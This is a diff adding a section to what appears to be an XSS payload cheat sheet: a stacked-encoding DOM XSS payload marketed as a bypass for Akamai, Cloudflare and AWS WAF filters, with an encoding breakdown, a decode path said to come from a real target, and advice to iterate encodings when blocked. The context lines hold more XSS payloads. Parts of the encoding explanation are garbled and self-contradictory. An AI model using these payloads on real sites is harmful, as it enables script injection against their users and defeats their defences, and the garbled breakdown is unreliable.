@@ -19,6 +19,35 @@
 <svg><animate onbegin=alert(1) attributeName=x dur=1s>
 ```
 
+#### Stacked-encoding DOM XSS (Akamai-bypass reference)
+
+The WAF decodes the payload once; the target decodes twice. Stacking three encodings
+inside a single payload defeats Akamai / CF / AWS WAF regex filters because every
+dangerous keyword and metacharacter is hidden behind a second decode that only the
+app's client-side JS performs.
+
+```
+<a href=&#106avascript:'%5Cu003C'+'svg/'+'onload%5Cu003Dalert%5Cu0028)\\u003E'>Click
+```
+
+Encoding breakdown:
+- `&#106` — HTML entity decimal for `j`, hides the `javascript:` keyword from the WAF.
+- `%5C` — URL-encoded `\`, pairs with the following `u` so the URL-decoded
+  output becomes `<` etc. — i.e. the literal unicode-escape `<` is itself
+  obfuscated by writing the `u` as `u`.
+- `<` / `=` / `(` / `>` — Unicode escapes for `<`, `=`, `(`, `>`.
+
+Decode path the app takes (example from a real target):
+1. `URLSearchParams(window.location.search)` + `JSON.parse` — URL-decodes once, HTML
+   entities resolve: `<a href=javascript:'<'+'svg/'+'onload=alert()>'>`.
+2. `decodeURIComponent(o)` on the extracted value — Unicode escapes resolve:
+   `<a href=javascript:'<'+'svg/'+'onload=alert()>'>`.
+3. Final sink render — `<a href="javascript:'<svg/onload=alert()>'">` executes the SVG.
+
+Use this payload as the baseline when the target does **any** client-side decode of
+user input AND a WAF is between you and the sink. If it gets blocked, iterate the
+layer order: `url→html-entity→unicode`, `html-entity→unicode→url`, etc.
+
 ### Context-Specific
 ```
 # In attribute: " onmouseover="alert(1)" x="
